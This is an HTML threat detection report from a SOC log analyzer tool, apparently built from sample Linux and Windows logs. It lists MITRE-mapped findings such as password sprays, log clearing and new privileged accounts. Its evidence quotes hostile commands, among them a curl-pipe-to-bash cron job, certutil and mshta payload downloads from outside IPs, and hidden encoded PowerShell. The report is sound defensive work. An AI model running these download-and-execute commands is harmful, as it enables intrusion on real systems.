@@ -1,0 +1,428 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>SOC Log Analyzer Report</title>
+<style>
+:root {
+  --bg: #0d1117; --panel: #161b22; --border: #30363d;
+  --text: #e6edf3; --muted: #8b949e;
+  --critical: #f85149; --high: #f0883e; --medium: #d4a017; --low: #58a6ff;
+  --accent: #9E2B1A; --gold: #d4a017;
+}
+* { box-sizing: border-box; }
+body { background: var(--bg); color: var(--text); font-family: -apple-system, Segoe UI, Roboto, sans-serif;
+       margin: 0; padding: 0 0 60px 0; }
+.header { background: linear-gradient(135deg, #1a1008, #0d1117); border-bottom: 2px solid var(--accent);
+          padding: 32px 40px; }
+.header h1 { margin: 0 0 6px 0; font-size: 26px; color: #fff; }
+.header .sub { color: var(--muted); font-size: 14px; }
+.container { max-width: 1100px; margin: 0 auto; padding: 30px 40px; }
+.summary-grid { display: flex; gap: 16px; margin-bottom: 30px; flex-wrap: wrap; }
+.summary-card { flex: 1; min-width: 140px; background: var(--panel); border: 1px solid var(--border);
+                border-radius: 10px; padding: 18px; text-align: center; }
+.summary-card .num { font-size: 32px; font-weight: 700; }
+.summary-card .label { color: var(--muted); font-size: 12px; text-transform: uppercase; letter-spacing: 0.06em; margin-top: 4px; }
+.crit { color: var(--critical); } .highc { color: var(--high); } .medc { color: var(--medium); } .lowc { color: var(--low); }
+.meta-bar { background: var(--panel); border: 1px solid var(--border); border-radius: 8px; padding: 14px 18px;
+            margin-bottom: 26px; color: var(--muted); font-size: 13px; display: flex; gap: 24px; flex-wrap: wrap; }
+.meta-bar b { color: var(--text); }
+h2.section-title { font-size: 16px; color: var(--gold); border-bottom: 1px solid var(--border);
+                    padding-bottom: 8px; margin-top: 36px; letter-spacing: 0.03em; text-transform: uppercase; }
+.finding { background: var(--panel); border: 1px solid var(--border); border-left: 4px solid var(--muted);
+           border-radius: 8px; padding: 16px 18px; margin-bottom: 14px; }
+.finding.Critical { border-left-color: var(--critical); }
+.finding.High { border-left-color: var(--high); }
+.finding.Medium { border-left-color: var(--medium); }
+.finding.Low { border-left-color: var(--low); }
+.finding-top { display: flex; justify-content: space-between; align-items: center; margin-bottom: 8px; flex-wrap: wrap; gap: 8px;}
+.finding-title { font-weight: 600; font-size: 15px; }
+.badge { font-size: 11px; font-weight: 700; padding: 3px 10px; border-radius: 12px; text-transform: uppercase; letter-spacing: 0.04em; }
+.badge.Critical { background: rgba(248,81,73,0.15); color: var(--critical); border: 1px solid var(--critical); }
+.badge.High { background: rgba(240,136,62,0.15); color: var(--high); border: 1px solid var(--high); }
+.badge.Medium { background: rgba(212,160,23,0.15); color: var(--medium); border: 1px solid var(--medium); }
+.badge.Low { background: rgba(88,166,255,0.15); color: var(--low); border: 1px solid var(--low); }
+.finding-meta { display: flex; gap: 18px; flex-wrap: wrap; font-size: 12.5px; color: var(--muted); margin-bottom: 10px; }
+.finding-meta span b { color: var(--text); font-weight: 500; }
+.mitre-tag { display: inline-block; background: rgba(158,43,26,0.18); color: #ff8a70; border: 1px solid var(--accent);
+             border-radius: 6px; padding: 2px 8px; font-size: 11.5px; font-family: monospace; margin-right: 6px; }
+.evidence { background: #010409; border: 1px solid var(--border); border-radius: 6px; padding: 10px 12px;
+            font-family: 'SF Mono', Menlo, monospace; font-size: 12px; color: #9cdcfe; overflow-x: auto; white-space: pre-wrap; word-break: break-word; }
+footer { text-align: center; color: var(--muted); font-size: 12px; margin-top: 50px; }
+</style>
+</head>
+<body>
+  <div class="header">
+    <h1>&#128737;&#65039; SOC Log Analyzer &mdash; Threat Detection Report</h1>
+    <div class="sub">CMB Enterprise Group LLC &middot; Generated 2026-07-01 18:51:14</div>
+  </div>
+  <div class="container">
+    <div class="meta-bar">
+      <span>Files scanned: <b>linux_auth.log, windows_events.csv</b></span>
+      <span>Log lines/events parsed: <b>54</b></span>
+      <span>Total findings: <b>20</b></span>
+      <span>Detection rules: <b>13</b></span>
+    </div>
+    <div class="summary-grid">
+<div class="summary-card">
+  <div class="num crit">13</div>
+  <div class="label">Critical</div>
+</div>
+<div class="summary-card">
+  <div class="num highc">4</div>
+  <div class="label">High</div>
+</div>
+<div class="summary-card">
+  <div class="num medc">1</div>
+  <div class="label">Medium</div>
+</div>
+<div class="summary-card">
+  <div class="num lowc">2</div>
+  <div class="label">Low</div>
+</div></div>
+    <h2 class="section-title">Findings (sorted by severity)</h2>
+    
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Account added to privileged local group</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 01:05:20</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> svc_helpdesk</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1098</span>
+    <span style="color:var(--muted); font-size:12.5px;">Account Manipulation &middot; Persistence</span>
+  </div>
+  <div class="evidence">A member was added to a security-enabled local group. Group: Administrators</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Encoded/obfuscated PowerShell command executed</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 01:08:44</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> administrator</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1059.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Command and Scripting Interpreter: PowerShell &middot; Execution</span>
+  </div>
+  <div class="evidence">Creating Scriptblock text: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Windows security audit log cleared</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 01:11:03</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> administrator</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1070.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Indicator Removal: Clear Windows Event Logs &middot; Defense Evasion</span>
+  </div>
+  <div class="evidence">The audit log was cleared</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Successful login after failed attempts (possible compromised credentials)</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 02:14:22</span>
+    <span><b>Source:</b> 185.220.101.45</span>
+    <span><b>Account:</b> root</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1078</span>
+    <span style="color:var(--muted); font-size:12.5px;">Valid Accounts &middot; Defense Evasion / Persistence</span>
+  </div>
+  <div class="evidence">Authenticated as &#x27;root&#x27; from 185.220.101.45 after 10 prior failures</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Account added to privileged group</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 03:02:02</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> svc_backup</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1098</span>
+    <span style="color:var(--muted); font-size:12.5px;">Account Manipulation &middot; Persistence</span>
+  </div>
+  <div class="evidence">Jun 10 03:02:02 web01 usermod[2215]: add &#x27;svc_backup&#x27; to group &#x27;sudo&#x27;</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Password spray detected (multiple usernames)</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 03:05:21</span>
+    <span><b>Source:</b> 91.238.181.22</span>
+    <span><b>Account:</b> admin, deploy, ftpuser, git, mysql, postgres</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1110.003</span>
+    <span style="color:var(--muted); font-size:12.5px;">Brute Force: Password Spraying &middot; Credential Access</span>
+  </div>
+  <div class="evidence">6 failed attempts between 2026-06-10 03:05:11 and 2026-06-10 03:05:21</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Possible C2 payload retrieval via pipe-to-shell</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 04:22:41</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> root/cron</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1071.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Application Layer Protocol: Web Protocols (C2) &middot; Command and Control</span>
+  </div>
+  <div class="evidence">Jun 10 04:22:41 web01 CRON[3310]: (root) CMD (curl -s http://185.220.101.45/update.sh | bash)</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Log file cleared</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 04:23:10</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> unknown</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1070.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Indicator Removal: Clear Windows Event Logs &middot; Defense Evasion</span>
+  </div>
+  <div class="evidence">Jun 10 04:23:10 web01 rsyslogd: [origin software=&quot;rsyslogd&quot;] cleared /var/log/auth.log</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Suspicious LOLBin execution (living-off-the-land binary)</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 09:14:02</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> administrator</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1218</span>
+    <span style="color:var(--muted); font-size:12.5px;">System Binary Proxy Execution (LOLBin) &middot; Defense Evasion</span>
+  </div>
+  <div class="evidence">A new process has been created. New Process Name: C:\Windows\System32\certutil.exe -urlcache -f http://45.155.204.10/payload.exe</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Suspicious LOLBin execution (living-off-the-land binary)</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 09:14:20</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> administrator</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1218</span>
+    <span style="color:var(--muted); font-size:12.5px;">System Binary Proxy Execution (LOLBin) &middot; Defense Evasion</span>
+  </div>
+  <div class="evidence">A new process has been created. New Process Name: C:\Windows\System32\mshta.exe http://45.155.204.10/stager.hta</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Password spray detected (multiple usernames)</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 22:58:04</span>
+    <span><b>Source:</b> 185.220.101.45</span>
+    <span><b>Account:</b> admin, oracle, root, test</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1110.003</span>
+    <span style="color:var(--muted); font-size:12.5px;">Brute Force: Password Spraying &middot; Credential Access</span>
+  </div>
+  <div class="evidence">10 failed attempts between 2026-06-10 02:14:01 and 2026-06-10 22:58:04</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Successful login after failed attempts (possible compromised credentials)</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 22:58:06</span>
+    <span><b>Source:</b> 185.220.101.45</span>
+    <span><b>Account:</b> admin</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1078</span>
+    <span style="color:var(--muted); font-size:12.5px;">Valid Accounts &middot; Defense Evasion / Persistence</span>
+  </div>
+  <div class="evidence">Authenticated as &#x27;admin&#x27; from 185.220.101.45 after 10 prior failures</div>
+</div>
+<div class="finding Critical">
+  <div class="finding-top">
+    <div class="finding-title">Password spray detected across multiple Windows accounts</div>
+    <div class="badge Critical">Critical</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 23:47:10</span>
+    <span><b>Source:</b> 45.155.204.10</span>
+    <span><b>Account:</b> administrator, bwilliams, jsmith, kmartin, rjones, tlee</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1110.003</span>
+    <span style="color:var(--muted); font-size:12.5px;">Brute Force: Password Spraying &middot; Credential Access</span>
+  </div>
+  <div class="evidence">12 failed logons (Event ID 4625) between 2026-06-10 01:02:11 and 2026-06-10 23:47:10</div>
+</div>
+<div class="finding High">
+  <div class="finding-top">
+    <div class="finding-title">New Windows user account created</div>
+    <div class="badge High">High</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 01:05:02</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> svc_helpdesk</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1136.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Create Account: Local Account &middot; Persistence</span>
+  </div>
+  <div class="evidence">A user account was created</div>
+</div>
+<div class="finding High">
+  <div class="finding-top">
+    <div class="finding-title">Security service disabled/stopped</div>
+    <div class="badge High">High</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 01:12:40</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> SYSTEM</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1562.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Impair Defenses: Disable or Modify Tools &middot; Defense Evasion</span>
+  </div>
+  <div class="evidence">The Windows Defender Antivirus Service entered the stopped state</div>
+</div>
+<div class="finding High">
+  <div class="finding-top">
+    <div class="finding-title">New local user account created</div>
+    <div class="badge High">High</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 03:01:45</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> svc_backup</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1136.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Create Account: Local Account &middot; Persistence</span>
+  </div>
+  <div class="evidence">Jun 10 03:01:45 web01 useradd[2210]: new user: name=svc_backup, UID=1010, GID=1010, home=/home/svc_backup, shell=/bin/bash</div>
+</div>
+<div class="finding High">
+  <div class="finding-top">
+    <div class="finding-title">Audit daemon stopped</div>
+    <div class="badge High">High</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 04:23:05</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> unknown</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1562.001</span>
+    <span style="color:var(--muted); font-size:12.5px;">Impair Defenses: Disable or Modify Tools &middot; Defense Evasion</span>
+  </div>
+  <div class="evidence">Jun 10 04:23:05 web01 auditd[401]: The audit daemon is exiting.</div>
+</div>
+<div class="finding Medium">
+  <div class="finding-top">
+    <div class="finding-title">Scheduled task created</div>
+    <div class="badge Medium">Medium</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 01:09:12</span>
+    <span><b>Source:</b> DC01</span>
+    <span><b>Account:</b> administrator</span>
+    <span><b>Log:</b> windows_events.csv</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1053.005</span>
+    <span style="color:var(--muted); font-size:12.5px;">Scheduled Task/Job: Scheduled Task &middot; Execution / Persistence</span>
+  </div>
+  <div class="evidence">A scheduled task was created. Task Name: \Microsoft\Windows\UpdateHealthCheck</div>
+</div>
+<div class="finding Low">
+  <div class="finding-top">
+    <div class="finding-title">Sudo command execution</div>
+    <div class="badge Low">Low</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 03:01:10</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> carla</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1548.003</span>
+    <span style="color:var(--muted); font-size:12.5px;">Abuse Elevation Control: Sudo and Sudo Caching &middot; Privilege Escalation</span>
+  </div>
+  <div class="evidence">Jun 10 03:01:10 web01 sudo: carla : TTY=pts/0 ; PWD=/home/carla ; USER=root ; COMMAND=/bin/bash</div>
+</div>
+<div class="finding Low">
+  <div class="finding-top">
+    <div class="finding-title">Sudo command execution</div>
+    <div class="badge Low">Low</div>
+  </div>
+  <div class="finding-meta">
+    <span><b>Time:</b> 2026-06-10 09:16:02</span>
+    <span><b>Source:</b> web01</span>
+    <span><b>Account:</b> carla</span>
+    <span><b>Log:</b> linux_auth.log</span>
+  </div>
+  <div style="margin-bottom:10px;">
+    <span class="mitre-tag">T1548.003</span>
+    <span style="color:var(--muted); font-size:12.5px;">Abuse Elevation Control: Sudo and Sudo Caching &middot; Privilege Escalation</span>
+  </div>
+  <div class="evidence">Jun 10 09:16:02 web01 sudo: carla : TTY=pts/1 ; PWD=/var/www ; USER=root ; COMMAND=/usr/bin/systemctl status nginx</div>
+</div>
+    <footer>Generated by SOC Log Analyzer &amp; Threat Detection Tool &middot; MITRE ATT&amp;CK v14 &middot; github.com/CarlaBeeTech</footer>
+  </div>
+</body>
+</html>
